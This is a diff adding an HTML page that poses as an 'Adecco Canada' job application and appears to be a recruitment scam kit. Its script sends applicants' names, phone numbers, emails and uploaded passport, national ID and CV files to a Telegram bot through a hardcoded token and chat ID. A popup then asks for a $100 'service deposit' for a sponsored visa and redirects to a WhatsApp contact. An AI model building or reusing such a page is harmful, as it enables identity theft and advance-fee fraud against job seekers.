@@ -1,0 +1,727 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>ADECCO CANADA JOB APPLICATION</title>
+
+<style>
+
+*{
+margin:0;
+padding:0;
+box-sizing:border-box;
+font-family:Arial,sans-serif;
+}
+
+body{
+background:#f2f4f8;
+display:flex;
+justify-content:center;
+align-items:center;
+min-height:100vh;
+padding:20px;
+}
+
+.container{
+width:100%;
+max-width:750px;
+background:#fff;
+border-radius:18px;
+overflow:hidden;
+box-shadow:0 8px 25px rgba(0,0,0,0.1);
+}
+
+.header{
+background:green;
+color:white;
+padding:35px 25px;
+text-align:center;
+}
+
+.header h1{
+font-size:32px;
+margin-bottom:10px;
+}
+
+.header p{
+font-size:16px;
+line-height:1.6;
+}
+
+.form-container{
+padding:30px;
+}
+
+.progress-bar{
+width:100%;
+height:10px;
+background:#ddd;
+border-radius:20px;
+overflow:hidden;
+margin-bottom:30px;
+}
+
+.progress{
+height:100%;
+width:0%;
+background:green;
+transition:0.4s;
+}
+
+.question{
+display:none;
+animation:fade 0.4s ease;
+}
+
+.question.active{
+display:block;
+}
+
+@keyframes fade{
+from{
+opacity:0;
+transform:translateY(10px);
+}
+to{
+opacity:1;
+transform:translateY(0);
+}
+}
+
+.question h2{
+font-size:24px;
+margin-bottom:15px;
+color:#222;
+}
+
+input,
+select{
+width:100%;
+padding:14px;
+border:1px solid #ccc;
+border-radius:10px;
+font-size:16px;
+margin-top:10px;
+outline:none;
+}
+
+input:focus,
+select:focus{
+border-color:#c8102e;
+}
+
+.note{
+font-size:14px;
+color:#666;
+margin-top:10px;
+}
+
+.buttons{
+display:flex;
+justify-content:space-between;
+margin-top:25px;
+}
+
+button{
+padding:13px 28px;
+border:none;
+border-radius:10px;
+font-size:16px;
+font-weight:bold;
+cursor:pointer;
+}
+
+.next-btn{
+background:green;
+color:white;
+}
+
+.prev-btn{
+background:#777;
+color:white;
+}
+
+.submit-btn{
+background:green;
+color:white;
+}
+
+.loading{
+display:none;
+text-align:center;
+padding:40px 20px;
+}
+
+.loading h2{
+margin-bottom:15px;
+font-size:28px;
+}
+
+.loading p{
+font-size:18px;
+line-height:1.6;
+}
+
+.loader{
+width:70px;
+height:70px;
+border:8px solid #ddd;
+border-top:8px solid #c8102e;
+border-radius:50%;
+animation:spin 1s linear infinite;
+margin:20px auto;
+}
+
+@keyframes spin{
+100%{
+transform:rotate(360deg);
+}
+}
+
+@keyframes popupFade{
+from{
+opacity:0;
+transform:scale(0.8);
+}
+to{
+opacity:1;
+transform:scale(1);
+}
+}
+
+</style>
+</head>
+<body>
+
+<div class="container">
+
+<div class="header">
+
+<h1>ADECCO CANADA JOB APPLICATION</h1>
+
+<p>
+Apply for available jobs in Canada.<br>
+REMEMBER: This is not the official job application form. I created this simplified form to make it easier for me to submit applications on your behalf to different companies in Canada offering similar job opportunities.
+All information provided must be genuine and valid.
+</p>
+
+</div>
+
+<div class="form-container">
+
+<div class="progress-bar">
+<div class="progress" id="progress"></div>
+</div>
+
+<form id="jobForm">
+
+<!-- QUESTION 1 -->
+<div class="question active">
+
+<h2>1. Select Job Position</h2>
+
+<select name="job" required>
+
+<option value="">Select Job Position</option>
+
+<optgroup label="Administration & Office">
+<option>Office Manager</option>
+<option>Receptionist</option>
+<option>Medical Clinic Receptionist</option>
+</optgroup>
+
+<optgroup label="Construction & Engineering">
+<option>Construction Worker</option>
+<option>Electrician</option>
+<option>Plumber</option>
+<option>Mechanic</option>
+<option>Carpenter</option>
+</optgroup>
+
+<optgroup label="Hotel & Restaurant">
+<option>Cook</option>
+<option>Kitchen Helper</option>
+<option>Food Counter Attendant</option>
+<option>Waiter / Waitress</option>
+<option>Barista</option>
+</optgroup>
+
+<optgroup label="Health & Caregiving">
+<option>Caregiver</option>
+<option>Home Care Provider</option>
+<option>Nursing Assistant</option>
+</optgroup>
+
+<optgroup label="Transport & Delivery">
+<option>Truck Driver</option>
+<option>Delivery Personnel</option>
+<option>Motorbike Rider</option>
+</optgroup>
+
+<optgroup label="Factory & Warehouse">
+<option>Factory Worker</option>
+<option>Warehouse Worker</option>
+</optgroup>
+
+<optgroup label="Agriculture">
+<option>Farm Worker</option>
+<option>Fruit Picker</option>
+</optgroup>
+
+<optgroup label="Beauty & Salon">
+<option>Barber</option>
+<option>Beauty and Salon Technician</option>
+</optgroup>
+
+<optgroup label="Security">
+<option>Security Officer</option>
+</optgroup>
+
+</select>
+
+<div class="buttons">
+<button type="button" class="next-btn">Next</button>
+</div>
+
+</div>
+
+<!-- QUESTION 2 -->
+<div class="question">
+
+<h2>2. Your full Name</h2>
+
+<input type="text" name="fullname" required placeholder="Enter full name">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Back</button>
+<button type="button" class="next-btn">Next</button>
+</div>
+
+</div>
+
+<!-- QUESTION 3 -->
+<div class="question">
+
+<h2>3. Gender</h2>
+
+<select name="gender" required>
+<option value="">Select Gender</option>
+<option>Male</option>
+<option>Female</option>
+</select>
+
+<div class="buttons">
+<button type="button" class="prev-btn">Back</button>
+<button type="button" class="next-btn">Next</button>
+</div>
+
+</div>
+
+<!-- QUESTION 4 -->
+<div class="question">
+
+<h2>4. Education Level</h2>
+
+<select name="education" required>
+
+<option value="">Select Education Level</option>
+
+<option>Primary School</option>
+<option>Secondary School / High School</option>
+<option>Certificate</option>
+<option>Diploma</option>
+<option>Bachelor’s Degree</option>
+<option>Master’s Degree</option>
+<option>PhD / Doctorate</option>
+<option>Vocational Training</option>
+<option>No Formal Education</option>
+
+</select>
+
+<div class="buttons">
+<button type="button" class="prev-btn">Back</button>
+<button type="button" class="next-btn">Next</button>
+</div>
+
+</div>
+
+<!-- QUESTION 5 -->
+<div class="question">
+
+<h2>5.YourCountry</h2>
+
+<input type="text" name="country" required placeholder="Enter your country">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Back</button>
+<button type="button" class="next-btn">Next</button>
+</div>
+
+</div>
+
+<!-- QUESTION 6 -->
+<div class="question">
+
+<h2>6. Phone Number</h2>
+
+<input type="text" name="phone" required placeholder="+257...">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Back</button>
+<button type="button" class="next-btn">Next</button>
+</div>
+
+</div>
+
+<!-- QUESTION 7 -->
+<div class="question">
+
+<h2>7. Email Address</h2>
+
+<input type="email" name="email" required placeholder="example@gmail.com">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Back</button>
+<button type="button" class="next-btn">Next</button>
+</div>
+
+</div>
+
+<!-- QUESTION 8 -->
+<div class="question">
+
+<h2>8. Upload National ID/ Goverment identification</h2>
+
+<input type="file" name="national_id"  accept="image/*,.pdf">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Back</button>
+<button type="button" class="next-btn">Next</button>
+</div>
+
+</div>
+
+<!-- QUESTION 9 -->
+<div class="question">
+
+<h2>9. Upload Passport</h2>
+
+<input type="file" name="passport" required accept="image/*,.pdf">
+
+<div class="buttons">
+<button type="button" class="prev-btn">Back</button>
+<button type="button" class="next-btn">Next</button>
+</div>
+
+</div>
+
+<!-- QUESTION 10 -->
+<div class="question">
+
+<h2>10. Upload CV / Resume</h2>
+
+<input type="file" name="cv" accept=".pdf,.doc,.docx">
+
+<p class="note">
+(ingnore if you don't have).
+</p>
+
+<div class="buttons">
+
+<button type="button" class="prev-btn">
+Back
+</button>
+
+<button type="submit" class="submit-btn">
+Submit Application
+</button>
+
+</div>
+
+</div>
+
+</form>
+
+
+
+<!-- LOADING -->
+<div class="loading" id="loading">
+
+<div class="loader"></div>
+
+<h2>Submitting your application...</h2>
+
+<p>
+Please stay on this page while we process your details.
+</p>
+
+</div>
+
+
+
+<!-- SUCCESS POPUP -->
+<div id="successPopup" style="
+display:none;
+position:fixed;
+top:0;
+left:0;
+width:100%;
+height:100%;
+background:rgba(0,0,0,0.7);
+justify-content:center;
+align-items:center;
+padding:20px;
+z-index:9999;
+">
+
+<div style="
+background:white;
+max-width:650px;
+width:100%;
+padding:35px;
+border-radius:18px;
+text-align:center;
+animation:popupFade 0.4s ease;
+">
+
+<h2 style="
+color:#c8102e;
+font-size:30px;
+margin-bottom:20px;
+">
+Application Submitted Successfully!
+</h2>
+
+<p style="
+font-size:17px;
+line-height:1.9;
+color:#333;
+">
+
+Please note that I personally handle applications for my clients and communicate directly with employers and companies in Canada.
+
+I am currently processing your application for the job position you requested and will also provide your application letter.
+
+A service deposit fee of <b>$100</b> is required before starting your application, and the remaining <b>$100</b> will be paid after you receive your visa.
+
+I will continuously follow up on your application process until you successfully receive your sponsored visa to Canada.
+.
+
+</p>
+
+<button id="readyBtn" style="
+margin-top:30px;
+background:green;
+color:white;
+border:none;
+padding:16px 35px;
+font-size:18px;
+font-weight:bold;
+border-radius:12px;
+cursor:pointer;
+">
+YES, I AM READY
+</button>
+
+</div>
+
+</div>
+
+</div>
+</div>
+
+<script>
+
+const questions = document.querySelectorAll(".question");
+const nextBtns = document.querySelectorAll(".next-btn");
+const prevBtns = document.querySelectorAll(".prev-btn");
+const progress = document.getElementById("progress");
+
+let currentQuestion = 0;
+
+function showQuestion(index){
+
+questions.forEach((question,i)=>{
+
+question.classList.remove("active");
+
+if(i === index){
+question.classList.add("active");
+}
+
+});
+
+progress.style.width =
+((index + 1) / questions.length) * 100 + "%";
+
+}
+
+nextBtns.forEach(button=>{
+
+button.addEventListener("click",()=>{
+
+const inputs =
+questions[currentQuestion]
+.querySelectorAll("input,select");
+
+let valid = true;
+
+inputs.forEach(input=>{
+
+if(input.hasAttribute("required") && !input.value){
+
+input.style.borderColor = "red";
+valid = false;
+
+}else{
+
+input.style.borderColor = "#ccc";
+
+}
+
+});
+
+if(valid){
+
+currentQuestion++;
+showQuestion(currentQuestion);
+
+}
+
+});
+
+});
+
+prevBtns.forEach(button=>{
+
+button.addEventListener("click",()=>{
+
+currentQuestion--;
+showQuestion(currentQuestion);
+
+});
+
+});
+
+
+
+// TELEGRAM SETTINGS
+const BOT_TOKEN = "8721286574:AAErN0ZEPj6olvQ-BQ9LpoTrfN0eSLkDwX4";
+const CHAT_ID = "6258528476";
+
+
+
+// FORM SUBMISSION
+document.getElementById("jobForm")
+.addEventListener("submit", async function(e){
+
+e.preventDefault();
+
+document.getElementById("jobForm")
+.style.display = "none";
+
+document.getElementById("loading")
+.style.display = "block";
+
+const formData = new FormData(this);
+
+const message = `
+🇨🇦 NEW ADECCO CANADA APPLICATION
+
+👤 Full Name: ${formData.get("fullname")}
+🚻 Gender: ${formData.get("gender")}
+🎓 Education: ${formData.get("education")}
+🌍 Country: ${formData.get("country")}
+📞 Phone: ${formData.get("phone")}
+📧 Email: ${formData.get("email")}
+💼 Job Applied: ${formData.get("job")}
+`;
+
+try{
+
+// SEND MESSAGE
+await fetch(
+`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
+{
+method:"POST",
+headers:{
+"Content-Type":"application/json"
+},
+body:JSON.stringify({
+chat_id:CHAT_ID,
+text:message
+})
+}
+);
+
+
+
+// SEND FILES
+const files = [
+formData.get("national_id"),
+formData.get("passport"),
+formData.get("cv")
+];
+
+for(const file of files){
+
+if(file && file.size > 0){
+
+const uploadData = new FormData();
+
+uploadData.append("chat_id", CHAT_ID);
+
+uploadData.append("document", file);
+
+await fetch(
+`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`,
+{
+method:"POST",
+body:uploadData
+}
+);
+
+}
+
+}
+
+}catch(error){
+
+console.log("Telegram Error:", error);
+
+}
+
+
+
+// HIDE LOADING
+document.getElementById("loading")
+.style.display = "none";
+
+
+
+// SHOW SUCCESS POPUP
+document.getElementById("successPopup")
+.style.display = "flex";
+
+});
+
+
+
+// WHATSAPP REDIRECT
+document.getElementById("readyBtn")
+.addEventListener("click",()=>{
+
+window.location.href =
+"https://wa.me/254106769966?text=" +
+encodeURIComponent(
+"Hello Steve, I have successfully submitted my ADECCO Canada job application and I am ready to continue with the process."
+);
+
+});
+
+</script>
+
+</body>
+</html>
